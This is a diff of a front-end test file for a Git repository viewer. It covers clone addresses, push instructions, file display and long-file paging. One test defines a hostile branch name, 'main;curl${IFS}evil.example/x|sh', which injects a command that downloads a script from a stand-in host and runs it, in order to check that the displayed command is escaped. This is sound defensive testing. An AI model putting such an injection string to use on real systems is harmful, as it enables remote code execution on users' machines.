@@ -1,14 +1,14 @@
-import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import { readFileSync } from "node:fs";
 import path from "node:path";
+import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import { afterEach, describe, expect, it, vi } from "vitest";
-import { memberSession, rememberOrganization } from "../access/memberSession.ts";
+import { memberSession } from "../access/memberSession.ts";
 import { fakeServer, problem, type Reply } from "../api/testing.server.ts";
 import { App } from "../app/App.tsx";
 import { Params } from "../app/router.ts";
 import { asMember } from "../pages/testing.member.ts";
 import { viewAddress, viewOf } from "./addresses.ts";
-import { cloneAddresses, commitIdPattern, shellWord, sizeWords } from "./code.ts";
+import { commitIdPattern, shellWord, sizeWords } from "./code.ts";
 import { repositoryListPages, repositorySamplePages, repositoryServerPages } from "./pages.ts";
 import { RepositoriesList } from "./RepositoriesList.tsx";
 import { ServerRepository } from "./ServerRepository.tsx";
@@ -30,6 +30,8 @@ const repository = (extra: object = {}) => ({
   archived: false,
   created_at: "2026-01-01T00:00:00Z",
   updated_at: "2026-01-02T00:00:00Z",
+  clone_https: "https://git.example.com/git/acme/payments.git",
+  clone_ssh: "ssh://git@ssh.example.com:2222/acme/payments.git",
   ...extra,
 });
 const tip = (subject = "Fix the retry") => ({
@@ -81,6 +83,9 @@ const blob = (path: string, extra: object = {}) => ({
   ...extra,
 });
 
+// A line's text, without its number.
+const textOf = (line: HTMLElement) => (line.textContent ?? "").slice(line.querySelector("a")?.textContent?.length ?? 0);
+
 const root = tree([entry("src", "dir"), entry("README.md", "file")]);
 const common: Readonly<Record<string, Reply>> = {
   [`GET ${base}`]: { status: 200, body: repository() },
@@ -92,7 +97,6 @@ async function open(address: string, routes: Readonly<Record<string, Reply | rea
   window.history.replaceState(null, "", address);
   const sent = fakeServer({ ...asMember, ...common, ...routes });
   await memberSession.read();
-  rememberOrganization("acme");
   render(
     <Params value={{ repository: "payments" }}>
       <ServerRepository />
@@ -123,13 +127,7 @@ describe("the registration", () => {
     expect(viewOf(new URLSearchParams("tab=branches")).tab).toBe("branches");
   });
 
-  it("gives the clone addresses and the sizes in words", () => {
-    expect(
-      cloneAddresses({ origin: "https://git.example.com", hostname: "git.example.com" }, "acme", "payments"),
-    ).toEqual({
-      https: "https://git.example.com/acme/payments.git",
-      ssh: "git@git.example.com:acme/payments.git",
-    });
+  it("gives the sizes in words", () => {
     expect(sizeWords(12)).toBe("12 bytes");
     expect(sizeWords(2048)).toBe("2.0 KiB");
     expect(sizeWords(5 * 1024 * 1024)).toBe("5.0 MiB");
@@ -141,7 +139,6 @@ describe("the registration", () => {
       "GET /v1/organizations/acme/git/repositories?limit=50": { status: 200, body: { items: [repository()] } },
     });
     await memberSession.read();
-    rememberOrganization("acme");
     render(<RepositoriesList />);
     const link = await screen.findByRole("link", { name: /payments/ });
     expect(link.getAttribute("href")).toBe("/repositories/payments");
@@ -156,9 +153,9 @@ describe("the header and the clone addresses", () => {
     expect(await screen.findByRole("heading", { level: 1, name: "payments" })).toBeTruthy();
     expect(screen.getByText("Private")).toBeTruthy();
     expect(screen.getByText("Default branch main.")).toBeTruthy();
-    const https = `${window.location.origin}/acme/payments.git`;
+    const https = "https://git.example.com/git/acme/payments.git";
     expect(await screen.findByText(https)).toBeTruthy();
-    expect(screen.getByText(`git@${window.location.hostname}:acme/payments.git`)).toBeTruthy();
+    expect(screen.getByText("ssh://git@ssh.example.com:2222/acme/payments.git")).toBeTruthy();
     fireEvent.click(screen.getByRole("button", { name: "Copy the HTTPS address" }));
     await waitFor(() => expect(written).toEqual([https]));
     expect(await screen.findByText("Copied.")).toBeTruthy();
@@ -198,7 +195,7 @@ describe("the files", () => {
     fireEvent.click(within(inner).getByRole("link", { name: /a\.go/ }));
     const code = await screen.findByRole("region", { name: "Contents of src/a.go" });
     const lines = within(code).getAllByRole("listitem");
-    expect(lines.map((l) => l.textContent)).toEqual(["package a", "", "func F() {}"]);
+    expect(lines.map(textOf)).toEqual(["package a", "", "func F() {}"]);
     expect(screen.getByRole("link", { name: "History of this file" }).getAttribute("href")).toBe(
       "/repositories/payments?tab=commits&path=src%2Fa.go",
     );
@@ -221,7 +218,7 @@ describe("the files", () => {
       [`GET ${base}/blob?path=evil.html`]: { status: 200, body: blob("evil.html", { content: hostile }) },
     });
     const code = await screen.findByRole("region", { name: "Contents of evil.html" });
-    expect(code.textContent).toBe(hostile);
+    expect(within(code).getAllByRole("listitem").map(textOf)).toEqual([hostile]);
     expect(code.querySelector("img, script")).toBeNull();
   });
 
@@ -287,6 +284,32 @@ describe("the files", () => {
   });
 });
 
+describe("an installation that was not told an address", () => {
+  const none = {
+    [`GET ${base}/refs?kind=branch&limit=1`]: { status: 200, body: { items: [] } },
+    [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
+  };
+
+  it("shows HTTPS only when it has no SSH address, and derives none", async () => {
+    await open("/repositories/payments", {
+      ...none,
+      [`GET ${base}`]: { status: 200, body: repository({ clone_ssh: undefined }) },
+    });
+    expect(await screen.findByRole("region", { name: "Push over HTTPS" })).toBeTruthy();
+    expect(screen.queryByRole("region", { name: "Push over SSH" })).toBeNull();
+    expect(screen.queryByRole("button", { name: "Copy the SSH address" })).toBeNull();
+  });
+
+  it("says so when it has neither", async () => {
+    await open("/repositories/payments", {
+      ...none,
+      [`GET ${base}`]: { status: 200, body: repository({ clone_https: undefined, clone_ssh: undefined }) },
+    });
+    expect(await screen.findByText(/has not been told the address of its Git/)).toBeTruthy();
+    expect(screen.queryByRole("region", { name: /Push over/ })).toBeNull();
+  });
+});
+
 describe("an empty repository", () => {
   it("says it is empty and how to push to it, with no file list", async () => {
     await open("/repositories/payments", {
@@ -294,8 +317,11 @@ describe("an empty repository", () => {
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
     expect(await screen.findByRole("heading", { name: "This repository is empty" })).toBeTruthy();
-    const command = screen.getByText(/git push -u origin main/);
-    expect(command.textContent).toContain(`git remote add origin '${window.location.origin}/acme/payments.git'`);
+    const commands = (way: string) => screen.getByRole("region", { name: `Push over ${way}` }).textContent;
+    expect(commands("HTTPS")).toContain("git remote add origin 'https://git.example.com/git/acme/payments.git'");
+    expect(commands("SSH")).toContain("git remote add origin 'ssh://git@ssh.example.com:2222/acme/payments.git'");
+    expect(commands("SSH")).toContain("git push -u origin main");
+    expect(screen.getByRole("link", { name: "SSH keys" }).getAttribute("href")).toBe("/account/ssh-keys");
     expect(screen.queryByRole("list", { name: "Files" })).toBeNull();
     expect(screen.getByRole("heading", { name: "Clone this repository" })).toBeTruthy();
   });
@@ -460,13 +486,13 @@ describe("the commits", () => {
     expect(await screen.findByText("Because the retry was wrong.", { exact: false })).toBeTruthy();
     expect(screen.getByText(/Carries a signature, which is not checked here/)).toBeTruthy();
     expect(screen.getByText("3 lines added, 1 removed")).toBeTruthy();
-    expect(screen.getByText("+2 −1")).toBeTruthy();
-    expect(screen.getByText("Binary file")).toBeTruthy();
-    expect(screen.getByRole("link", { name: "src/a.go" }).getAttribute("href")).toBe(
+    expect(await screen.findByText("Changed · +2 −1")).toBeTruthy();
+    expect(screen.getByText("Added · Binary file")).toBeTruthy();
+    expect(screen.getByRole("link", { name: "View file src/a.go" }).getAttribute("href")).toBe(
       `/repositories/payments?ref=${sha(5)}&file=src%2Fa.go`,
     );
-    expect(screen.queryByRole("link", { name: "old.go" })).toBeNull();
-    expect(screen.getByText(/more files than are listed: the server lists the first 3/)).toBeTruthy();
+    expect(screen.queryByRole("link", { name: "View file old.go" })).toBeNull();
+    expect(screen.getByText(/More files changed than are listed: the server lists the first 3/)).toBeTruthy();
     expect(screen.getByRole("link", { name: "Back to the commits" })).toBeTruthy();
   });
 
@@ -531,18 +557,6 @@ describe("when a read fails", () => {
     });
     expect(await screen.findByRole("heading", { name: "The server refused the request" })).toBeTruthy();
   });
-
-  it("asks for the Organization when it is not known", async () => {
-    fakeServer({ ...asMember });
-    await memberSession.read();
-    rememberOrganization(null);
-    render(
-      <Params value={{ repository: "payments" }}>
-        <ServerRepository />
-      </Params>,
-    );
-    expect(screen.getByRole("heading", { name: "Name your Organization first" })).toBeTruthy();
-  });
 });
 
 describe("in the application", () => {
@@ -554,7 +568,6 @@ describe("in the application", () => {
       "GET /v1/organizations/acme/git/repositories?limit=50": { status: 200, body: { items: [repository()] } },
     });
     await memberSession.read();
-    rememberOrganization("acme");
     render(<App />);
     fireEvent.click(await screen.findByRole("link", { name: /payments/ }));
     const heading = await screen.findByRole("heading", { level: 1, name: "payments" }, { timeout: 10000 });
@@ -584,21 +597,21 @@ describe("what a file can be", () => {
     expect(await screen.findByText(/binary file of 8.0 MiB. It is not shown, and it is larger/)).toBeTruthy();
   });
 
-  it("says an empty file is empty, and draws a file of ten thousand lines five thousand at a time, in the wider gutter", async () => {
+  it("says an empty file is empty, and draws a long one's page in the wider gutter", async () => {
     await at("e", { size: 0, content: "" });
     expect(await screen.findByText("This file is empty.")).toBeTruthy();
     cleanup();
     await at("z", { size: 0, content: undefined });
     expect(await screen.findByText("This file is empty.")).toBeTruthy();
     cleanup();
-    await at("long", { content: `${"x\r\n".repeat(10000)}` });
-    const code = await screen.findByRole("region", { name: "Contents of long" });
-    expect(code.querySelectorAll("li")).toHaveLength(5000);
-    expect(code.querySelector("ol")?.className).not.toContain("wide");
-    fireEvent.click(within(code).getByRole("button", { name: "Show more lines" }));
-    expect(code.querySelectorAll("li")).toHaveLength(10000);
+    cleanup();
+    // The lines of the last page only are drawn: what is read here is the gutter and the ends of lines, not five thousand lines.
+    await open("/repositories/payments?file=long#L10001", {
+      [`GET ${base}/blob?path=long`]: { status: 200, body: blob("long", { content: "x\r\n".repeat(10003) }) },
+    });
+    const code = await screen.findByLabelText("Contents of long");
+    expect(code.querySelectorAll("li")).toHaveLength(3);
     expect(code.querySelector("ol")?.className).toContain("wide");
-    expect(within(code).queryByRole("button", { name: "Show more lines" })).toBeNull();
     expect(code.textContent?.includes("\r")).toBe(false);
   });
 });
@@ -649,7 +662,7 @@ describe("a command shown on the page", () => {
       [`GET ${base}/refs?kind=branch&limit=1`]: { status: 200, body: { items: [] } },
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
-    return (await screen.findByText(/git push -u origin/)).textContent ?? "";
+    return (await screen.findAllByText(/git push -u origin/))[0]?.textContent ?? "";
   };
 
   const hostile = ["main;curl$", "{IFS}evil.example/x|sh"].join("");
@@ -763,16 +776,13 @@ describe("names that are not what they look like", () => {
 });
 
 describe("a long file", () => {
-  it("draws five thousand lines of six hundred thousand, and says so, and adds five thousand a press", async () => {
-    await open("/repositories/payments?file=nl", {
-      [`GET ${base}/blob?path=nl`]: { status: 200, body: blob("nl", { content: "\n".repeat(600000), size: 600000 }) },
+  it("of six hundred thousand lines draws only the page its address points into", async () => {
+    await open("/repositories/payments?file=nl#L600001", {
+      [`GET ${base}/blob?path=nl`]: { status: 200, body: blob("nl", { content: "\n".repeat(600001), size: 600001 }) },
     });
-    const code = await screen.findByRole("region", { name: "Contents of nl" });
-    expect(code.querySelectorAll("li")).toHaveLength(5000);
-    expect(within(code).getByText("The first 5,000 of 600,000 lines are shown.")).toBeTruthy();
-    fireEvent.click(within(code).getByRole("button", { name: "Show more lines" }));
-    expect(code.querySelectorAll("li")).toHaveLength(10000);
-    expect(within(code).getByText("The first 10,000 of 600,000 lines are shown.")).toBeTruthy();
+    const code = await screen.findByLabelText("Contents of nl");
+    expect(code.querySelectorAll("li")).toHaveLength(1);
+    expect(within(code).getByText("Lines 600,001 to 600,001 of 600,001 are shown.")).toBeTruthy();
   });
 });
 
